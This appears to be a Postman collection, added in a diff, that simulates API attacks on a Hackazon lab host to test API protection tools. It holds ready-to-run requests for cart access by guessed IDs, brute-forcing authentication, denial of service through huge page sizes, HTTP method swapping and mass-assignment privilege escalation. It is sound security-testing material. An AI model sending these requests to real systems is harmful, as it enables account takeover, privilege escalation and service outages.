@@ -1,0 +1,1962 @@
+{
+	"info": {
+		"_postman_id": "15d50e15-a315-49c1-bcfb-566f00d61a31",
+		"name": "API Attacks",
+		"schema": "https://schema.getpostman.com/json/collection/v2.1.0/collection.json",
+		"_exporter_id": "20147854"
+	},
+	"item": [
+		{
+			"name": "Attack Commands",
+			"item": [
+				{
+					"name": "Broken Object Level Authorisation",
+					"item": [
+						{
+							"name": "Attempt to access someone else's cart",
+							"event": [
+								{
+									"listen": "prerequest",
+									"script": {
+										"exec": [
+											"var saltLabHackazonHost = pm.environment.get(\"saltLabHackazonHost\")",
+											"var authzToken = pm.environment.get(\"authzToken\")",
+											"",
+											"pm.sendRequest({",
+											"    url: 'https://'+saltLabHackazonHost+'/api/cart/my?uid=9dtpkgm8p0tm4hqnooejj5qk33',",
+											"    method: 'GET',",
+											"    header: {",
+											"        'Authorization': authzToken",
+											"    },",
+											"",
+											"}, function (err, res) {",
+											"    if (err) throw new Error(err);",
+											"    var jsonData = JSON.parse(res.text());",
+											"    console.log(jsonData.id)",
+											"    pm.environment.set(\"cartId\", jsonData.id)",
+											"    ",
+											"});",
+											"",
+											"pm.environment.set(\"isGuest\", Math.floor((Math.random() * 1) + 1))",
+											""
+										],
+										"type": "text/javascript"
+									}
+								},
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 200\", function () {",
+											"    pm.response.to.have.status(200);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "PUT",
+								"header": [
+									{
+										"key": "Content-Type",
+										"name": "Content-Type",
+										"value": "application/json; charset=UTF-8",
+										"type": "text"
+									},
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator",
+										"type": "text"
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": "{\n    \"billing_address_id\": \"{{$randomInt}}\",\n    \"created_at\": \"2020-02-24 15:15:26\",\n    \"customer_email\": \"{{$randomEmail}}\",\n    \"customer_id\": {{$randomInt}},\n    \"customer_is_guest\": {{isGuest}},\n    \"id\": {{cartItemId}},\n    \"items\": [\n        {\n            \"cart_id\": {{$randomInt}},\n            \"created_at\": \"2020-02-24 17:15:26\",\n            \"id\": {{$randomInt}},\n            \"name\": \"\\r\\n {{$randomProduct}} \\r\\n\",\n            \"price\": {{$randomPrice}},\n            \"product_id\": {{product_id}},\n            \"qty\": {{qty}},\n            \"updated_at\": \"2020-02-24 17:15:26\"\n        }\n    ],\n    \"items_count\": {{$randomInt}},\n    \"items_qty\": {{qty}},\n    \"last_step\": {{$randomInt}},\n    \"payment_method\": \"creditcard\",\n    \"shipping_address_id\": \"{{$randomInt}}\",\n    \"shipping_method\": \"mail\",\n    \"total_price\": {{$randomPrice}},\n    \"uid\": \"9dtpkgm8p0tm4hqnooejj5qko4\",\n    \"updated_at\": \"2020-02-24 15:15:26\"\n}",
+									"options": {
+										"raw": {
+											"language": "json"
+										}
+									}
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/cart/{{cartId}}",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"cart",
+										"{{cartId}}"
+									]
+								},
+								"description": "In this BOLA attack, we're trying to access someone else cart by generating cart ID in the query param. **{{cartId}}**"
+							},
+							"response": []
+						},
+						{
+							"name": "Add customer address and billing to cart",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 200\", function () {",
+											"    pm.response.to.have.status(200);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "PUT",
+								"header": [
+									{
+										"key": "Content-Type",
+										"name": "Content-Type",
+										"type": "text",
+										"value": "application/json"
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": "{\n    \"billing_address_id\": \"12\",\n    \"created_at\": \"2020-02-24 15:15:26\",\n    \"customer_email\": \"test_user@example.com\",\n    \"customer_id\": 1,\n    \"customer_is_guest\": 1,\n    \"id\": 27,\n    \"items\": [\n        {\n            \"cart_id\": 27,\n            \"created_at\": \"2020-02-24 17:15:26\",\n            \"id\": 35,\n            \"name\": \"\\r\\nMartha Stewart Crafts Pom Poms, Pink, 2 Sizes\\r\\n\",\n            \"price\": 10.0,\n            \"product_id\": 3,\n            \"qty\": 1,\n            \"updated_at\": \"2020-02-24 17:15:26\"\n        }\n    ],\n    \"items_count\": 1,\n    \"items_qty\": 1,\n    \"last_step\": 0,\n    \"payment_method\": \"creditcard\",\n    \"shipping_address_id\": \"11\",\n    \"shipping_method\": \"mail\",\n    \"total_price\": 10.0,\n    \"uid\": \"nsnugv6og1t8m3t2o78qjbpte0\",\n    \"updated_at\": \"2020-02-24 15:15:26\"\n}"
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/cart/12345678",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"cart",
+										"12345678"
+									]
+								}
+							},
+							"response": []
+						}
+					],
+					"event": [
+						{
+							"listen": "prerequest",
+							"script": {
+								"type": "text/javascript",
+								"exec": [
+									""
+								]
+							}
+						},
+						{
+							"listen": "test",
+							"script": {
+								"type": "text/javascript",
+								"exec": [
+									""
+								]
+							}
+						}
+					]
+				},
+				{
+					"name": "Broken Authentication",
+					"item": [
+						{
+							"name": "Request api/auth without authorization header",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 401\", function () {",
+											"    pm.response.to.have.status(401);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "noauth"
+								},
+								"method": "GET",
+								"header": [
+									{
+										"key": "User-Agent",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)"
+									},
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator",
+										"type": "text"
+									}
+								],
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/auth",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"auth"
+									]
+								},
+								"description": "In this Broken Authentication attack, we're removing the authorization header."
+							},
+							"response": []
+						},
+						{
+							"name": "Add product to cart without Autorization token.",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 401\", function () {",
+											"    pm.response.to.have.status(401);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "noauth"
+								},
+								"method": "PUT",
+								"header": [
+									{
+										"key": "Content-Type",
+										"name": "Content-Type",
+										"type": "text",
+										"value": "application/json"
+									},
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator",
+										"type": "text"
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": "{\n    \"cart_id\": 24,\n    \"created_at\": \"2020-02-24 16:22:21\",\n    \"id\": 31,\n    \"name\": \"\\r\\nMartha Stewart Crafts , 12ft\\r\\n\",\n    \"price\": 5.3,\n    \"product_id\": 2,\n    \"qty\": 3,\n    \"updated_at\": \"2020-02-24 16:22:21\"\n}",
+									"options": {
+										"raw": {
+											"language": "json"
+										}
+									}
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/cartItems/31",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"cartItems",
+										"31"
+									]
+								},
+								"description": "In this Broken Authentication attack, we're adding products to the cart without the authorization header."
+							},
+							"response": []
+						},
+						{
+							"name": "Brute force on authentication",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 401\", function () {",
+											"    pm.response.to.have.status(401);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								},
+								{
+									"listen": "prerequest",
+									"script": {
+										"exec": [
+											"var saltLabHackazonHost = pm.environment.get(\"saltLabHackazonHost\")",
+											"",
+											"pm.sendRequest({",
+											"    url: 'https://'+saltLabHackazonHost+'/api/auth',",
+											"    method: 'GET',",
+											"    header: {",
+											"        'Authorization': 'abcdefghijklmnop'",
+											"    },",
+											"",
+											"}, function (err, res) {",
+											"    if (err) throw new Error(err);",
+											"});",
+											""
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "basic",
+									"basic": [
+										{
+											"key": "username",
+											"value": "test",
+											"type": "string"
+										},
+										{
+											"key": "password",
+											"value": "test",
+											"type": "string"
+										}
+									]
+								},
+								"method": "GET",
+								"header": [],
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/auth",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"auth"
+									]
+								},
+								"description": "In this Broken Authentication attack, we're brute-forcing the auth endpoint"
+							},
+							"response": []
+						}
+					],
+					"description": "When you run the collection set this requst to 200 iterations to simulate excessive usage.\n\n\n\nAuthentication mechanisms are often implemented incorrectly allowing attackers to compromise authentication tokens or exploit implementation flaws and assume the identity of other users. \n\nCommon examples are brute-force and credential stuffing and high volume of the same API call with minor changes.\n\nFor example, password recovery often uses an SMS sent to the customer’s phone. An attacker can try 999,999 codes within a few minutes, if the API does not implement a rate limiting policy. \n\nAPI protection solutions should profile the average usage for every API endpoint to detect abnormally excessive calling of a specific API endpoint.\n",
+					"event": [
+						{
+							"listen": "prerequest",
+							"script": {
+								"type": "text/javascript",
+								"exec": [
+									""
+								]
+							}
+						},
+						{
+							"listen": "test",
+							"script": {
+								"type": "text/javascript",
+								"exec": [
+									""
+								]
+							}
+						}
+					]
+				},
+				{
+					"name": "Lack of Resources and Rate Limiting",
+					"item": [
+						{
+							"name": "DOS Attempt (per_page:1000000)",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 200\", function () {",
+											"    pm.response.to.have.status(200);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "GET",
+								"header": [
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator"
+									},
+									{
+										"key": "User-Agent",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)"
+									}
+								],
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/category?page=1&per_page=1000000",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"category"
+									],
+									"query": [
+										{
+											"key": "page",
+											"value": "1"
+										},
+										{
+											"key": "per_page",
+											"value": "1000000"
+										}
+									]
+								},
+								"description": "In this Resource and Rate Limiting attack, we're trying to do a DOS attack on the server."
+							},
+							"response": []
+						},
+						{
+							"name": "DOS Attempt (per_page:1500000)",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 200\", function () {",
+											"    pm.response.to.have.status(200);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "GET",
+								"header": [
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator"
+									},
+									{
+										"key": "User-Agent",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)"
+									}
+								],
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/category?page=1&per_page=1500000",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"category"
+									],
+									"query": [
+										{
+											"key": "page",
+											"value": "1"
+										},
+										{
+											"key": "per_page",
+											"value": "1500000"
+										}
+									]
+								},
+								"description": "In this Resource and Rate Limiting attack, we're trying to do a DOS attack on the server."
+							},
+							"response": []
+						},
+						{
+							"name": "DOS attempt (per_page:30000000)",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 200\", function () {",
+											"    pm.response.to.have.status(200);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "GET",
+								"header": [
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator"
+									},
+									{
+										"key": "User-Agent",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)"
+									}
+								],
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/category?page=1&per_page=30000000",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"category"
+									],
+									"query": [
+										{
+											"key": "page",
+											"value": "1"
+										},
+										{
+											"key": "per_page",
+											"value": "30000000"
+										}
+									]
+								},
+								"description": "In this Resource and Rate Limiting attack, we're trying to do a DOS attack on the server."
+							},
+							"response": []
+						}
+					],
+					"description": "APIs often fail to impose restrictions on the size or number of times a resource can be requested. \r\n\r\nAttacks not only impact server performance (e.g. slow response or DoS), but can also lead to authentication attacks (e.g. brute force) and excessive data leakage.\r\n\r\nAPI protection solutions should identify and report on abnormally long query values specified as part of API queries. Additionally, they should monitor and track excessive API access per endpoint to prevent DoS and DDoS attacks. \r\n",
+					"event": [
+						{
+							"listen": "prerequest",
+							"script": {
+								"type": "text/javascript",
+								"exec": [
+									""
+								]
+							}
+						},
+						{
+							"listen": "test",
+							"script": {
+								"type": "text/javascript",
+								"exec": [
+									""
+								]
+							}
+						}
+					]
+				},
+				{
+					"name": "Broken Function Level Authorization",
+					"item": [
+						{
+							"name": "Change Method from Put to Post",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 404\", function () {",
+											"    pm.response.to.have.status(404);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "POST",
+								"header": [
+									{
+										"key": "Content-Type",
+										"value": "application/json; charset=UTF-8",
+										"type": "text"
+									},
+									{
+										"key": "User-Agent",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)",
+										"type": "text"
+									},
+									{
+										"key": "secfu-script",
+										"value": "salt-attack-simulator",
+										"type": "text"
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": "{\n    \"active\": 1,\n    \"created_on\": \"2014-07-31 12:14:27\",\n    \"credit_card\": null,\n    \"credit_card_cvv\": null,\n    \"credit_card_expires\": null,\n    \"email\": \"test_user@example.com\",\n    \"first_name\": \"test\",\n    \"id\": 1,\n    \"last_login\": \"2014-07-31 15:43:01\",\n    \"last_name\": \"Doe\",\n    \"oauth_provider\": \"\",\n    \"oauth_uid\": \"\",\n    \"password\": null,\n    \"photo\": null,\n    \"recover_passw\": null,\n    \"rest_token\": null,\n    \"user_phone\": \"+1(999) 123-1231\",\n    \"username\": \"test_user\"\n}"
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/user/{{$randomInt}}",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"user",
+										"{{$randomInt}}"
+									]
+								},
+								"description": "In this Broken Function Level Authorization attack, we're trying to make a call of POST HTTP method instead of PUT HTTP method."
+							},
+							"response": []
+						},
+						{
+							"name": "Change Method from Post to Delete",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 405\", function () {",
+											"    pm.response.to.have.status(405);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "DELETE",
+								"header": [
+									{
+										"key": "Content-Type",
+										"value": "application/json",
+										"type": "text"
+									},
+									{
+										"key": "User-Agent",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)",
+										"type": "text"
+									},
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator",
+										"type": "text"
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": "{\n    \"comment\": \"\",\n    \"coupon_id\": \"\",\n    \"created_at\": \"2020-02-19 15:12:11\",\n    \"customer_email\": \"test_user@example.com\",\n    \"customer_firstname\": \"test_user\",\n    \"customer_id\": \"1\",\n    \"customer_lastname\": \"\",\n    \"discount\": \"0\",\n    \"id\": 0,\n    \"increment_id\": null,\n    \"orderAddress\": [],\n    \"orderItems\": [],\n    \"payment_method\": \"paypal\",\n    \"shipping_method\": \"express\",\n    \"status\": \"complete\",\n    \"total_price\": 0,\n    \"updated_at\": \"2020-02-19 15:12:11\"\n}",
+									"options": {
+										"raw": {
+											"language": "json"
+										}
+									}
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/order",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"order"
+									]
+								},
+								"description": "In this Broken Function Level Authorization attack, we're trying to make a call of DELETE HTTP method instead of POST HTTP method."
+							},
+							"response": []
+						}
+					],
+					"description": "Complex access control policies with different hierarchies, groups, roles, and unclear separation between administrative and regular functions, can lead to authorization flaws. \r\n\r\nAttackers can gain access to resources of other users and/or administrative functions.\r\n\r\nAPI protection solutions should baseline typical HTTP access patterns per API endpoint and per user to identify calls with unexpected HTTP methods to specific API endpoints in order to prevent  attackers from accessing unauthorized functionality and/or admin level capabilities.\r\n",
+					"event": [
+						{
+							"listen": "prerequest",
+							"script": {
+								"type": "text/javascript",
+								"exec": [
+									""
+								]
+							}
+						},
+						{
+							"listen": "test",
+							"script": {
+								"type": "text/javascript",
+								"exec": [
+									""
+								]
+							}
+						}
+					]
+				},
+				{
+					"name": "Parameter tampering",
+					"item": [
+						{
+							"name": "Update user settings with malformed userId",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 200\", function () {",
+											"    pm.response.to.have.status(200);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "PUT",
+								"header": [
+									{
+										"key": "Content-Type",
+										"name": "Content-Type",
+										"type": "text",
+										"value": "application/json"
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": "{\n    \"active\": 1,\n    \"created_on\": \"2014-07-31 12:14:27\",\n    \"credit_card\": null,\n    \"credit_card_cvv\": null,\n    \"credit_card_expires\": null,\n    \"email\": \"test_user@example.com\",\n    \"first_name\": \"test\",\n    \"id\": 1,\n    \"last_login\": \"2014-07-31 15:43:01\",\n    \"last_name\": \"Doe\",\n    \"oauth_provider\": \"\",\n    \"oauth_uid\": \"\",\n    \"password\": null,\n    \"photo\": null,\n    \"recover_passw\": null,\n    \"rest_token\": null,\n    \"user_phone\": \"+1(999) 123-1231\",\n    \"username\": \"{{saltLabHackazonUser}}\"\n}"
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/user/-123",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"user",
+										"-123"
+									]
+								}
+							},
+							"response": []
+						}
+					]
+				},
+				{
+					"name": "Mass Assignment",
+					"item": [
+						{
+							"name": "Priviledge escalation : add isSuperAdmin:true to customerAddress",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 200\", function () {",
+											"    pm.response.to.have.status(200);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "POST",
+								"header": [
+									{
+										"key": "Content-Type",
+										"name": "Content-Type",
+										"type": "text",
+										"value": "application/json"
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": "{\n    \"address_line_1\": \"dasdas\",\n    \"address_line_2\": \"dsadas\",\n    \"city\": \"dsads\",\n    \"country_id\": \"US\",\n    \"customer_id\": 1,\n    \"full_name\": \"test Doe\",\n    \"id\": null,\n    \"phone\": \"1212121\",\n    \"region\": \"dsadas\",\n    \"zip\": \"90210\",\n    \"isSuperAdmin\": \"true\"\n}"
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/customerAddress",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"customerAddress"
+									]
+								}
+							},
+							"response": []
+						},
+						{
+							"name": "admin_role:true",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 400\", function () {",
+											"    pm.response.to.have.status(400);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "PUT",
+								"header": [
+									{
+										"key": "Content-Type",
+										"value": "application/json; charset=UTF-8"
+									},
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator"
+									},
+									{
+										"key": "User-Agent",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)"
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": "{\n    \"active\": 1,\n    \"created_on\": \"2014-07-31 12:14:27\",\n    \"credit_card\": null,\n    \"credit_card_cvv\": null,\n    \"credit_card_expires\": null,\n    \"email\": \"test_user@example.com\",\n    \"first_name\": \"John\",\n    \"id\": 1,\n    \"last_login\": \"2014-07-31 15:43:01\",\n    \"last_name\": \"Doe\",\n    \"oauth_provider\": \"\",\n    \"oauth_uid\": \"\",\n    \"password\": null,\n    \"photo\": null,\n    \"recover_passw\": null,\n    \"rest_token\": null,\n    \"user_phone\": \"+1(999) 111-1231\",\n    \"username\": \"{{saltLabHackazonUser}}\",\n    \"admin_role\": \"true\"\n}"
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/user/1",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"user",
+										"1"
+									]
+								},
+								"description": "In this Mass Assignment attack, we're trying to assign **admin_role:true** to gain high privilege access."
+							},
+							"response": []
+						},
+						{
+							"name": "has_admin_role:true",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 400\", function () {",
+											"    pm.response.to.have.status(400);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "PUT",
+								"header": [
+									{
+										"key": "Content-Type",
+										"value": "application/json; charset=UTF-8"
+									},
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator"
+									},
+									{
+										"key": "User-Agent",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)"
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": "{\n    \"active\": 1,\n    \"created_on\": \"2014-07-31 12:14:27\",\n    \"credit_card\": null,\n    \"credit_card_cvv\": null,\n    \"credit_card_expires\": null,\n    \"email\": \"test_user@example.com\",\n    \"first_name\": \"John\",\n    \"id\": 1,\n    \"last_login\": \"2014-07-31 15:43:01\",\n    \"last_name\": \"Doe\",\n    \"oauth_provider\": \"\",\n    \"oauth_uid\": \"\",\n    \"password\": null,\n    \"photo\": null,\n    \"recover_passw\": null,\n    \"rest_token\": null,\n    \"user_phone\": \"+1(999) 111-1231\",\n    \"username\": \"{{saltLabHackazonUser}}\",\n    \"has_admin_role\": \"true\"\n}"
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/user/1",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"user",
+										"1"
+									]
+								},
+								"description": "In this Mass Assignment attack, we're trying to assign **has_admin_role:true** to gain high privilege access."
+							},
+							"response": []
+						},
+						{
+							"name": "system_user_true:admin",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 400\", function () {",
+											"    pm.response.to.have.status(400);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "PUT",
+								"header": [
+									{
+										"key": "Content-Type",
+										"value": "application/json; charset=UTF-8"
+									},
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator"
+									},
+									{
+										"key": "User-Agent",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)"
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": "{\n    \"active\": 1,\n    \"created_on\": \"2014-07-31 12:14:27\",\n    \"credit_card\": null,\n    \"credit_card_cvv\": null,\n    \"credit_card_expires\": null,\n    \"email\": \"test_user@example.com\",\n    \"first_name\": \"John\",\n    \"id\": 1,\n    \"last_login\": \"2014-07-31 15:43:01\",\n    \"last_name\": \"Doe\",\n    \"oauth_provider\": \"\",\n    \"oauth_uid\": \"\",\n    \"password\": null,\n    \"photo\": null,\n    \"recover_passw\": null,\n    \"rest_token\": null,\n    \"user_phone\": \"+1(999) 111-1231\",\n    \"username\": \"{{saltLabHackazonUser}}\",\n    \"system_user_type\": \"Admin\"\n}"
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/user/1",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
+									"path": [
+										"api",
+										"user",
+										"1"
+									]
+								},
+								"description": "In this Mass Assignment attack, we're trying to assign **system_user_true:admin** to gain high privilege access."
+							},
+							"response": []
+						},
+						{
+							"name": "permission_type:admin",
+							"event": [
+								{
+									"listen": "test",
+									"script": {
+										"exec": [
+											"pm.test(\"Status code is 400\", function () {",
+											"    pm.response.to.have.status(400);",
+											"});"
+										],
+										"type": "text/javascript"
+									}
+								}
+							],
+							"request": {
+								"auth": {
+									"type": "apikey",
+									"apikey": [
+										{
+											"key": "key",
+											"value": "Authorization",
+											"type": "string"
+										},
+										{
+											"key": "value",
+											"value": "{{authzToken}}",
+											"type": "string"
+										}
+									]
+								},
+								"method": "PUT",
+								"header": [
+									{
+										"key": "Content-Type",
+										"value": "application/json; charset=UTF-8"
+									},
+									{
+										"key": "secful-script",
+										"value": "salt-attack-simulator"
+									},
+									{
+										"key": "User-Agent",
+										"value": "Dalvik/2.1.0 (Linux; U; Android 9; Android SDK built for x86 Build/PSR1.180720.012)"
+									}
+								],
+								"body": {
+									"mode": "raw",
+									"raw": "{\n    \"active\": 1,\n    \"created_on\": \"2014-07-31 12:14:27\",\n    \"credit_card\": null,\n    \"credit_card_cvv\": null,\n    \"credit_card_expires\": null,\n    \"email\": \"test_user@example.com\",\n    \"first_name\": \"John\",\n    \"id\": 1,\n    \"last_login\": \"2014-07-31 15:43:01\",\n    \"last_name\": \"Doe\",\n    \"oauth_provider\": \"\",\n    \"oauth_uid\": \"\",\n    \"password\": null,\n    \"photo\": null,\n    \"recover_passw\": null,\n    \"rest_token\": null,\n    \"user_phone\": \"+1(999) 111-1231\",\n    \"username\": \"{{saltLabHackazonUser}}\",\n    \"permission_type\": \"Admin\"\n}"
+								},
+								"url": {
+									"raw": "https://{{saltLabHackazonHost}}/api/user/1",
+									"protocol": "https",
+									"host": [
+										"{{saltLabHackazonHost}}"
+									],
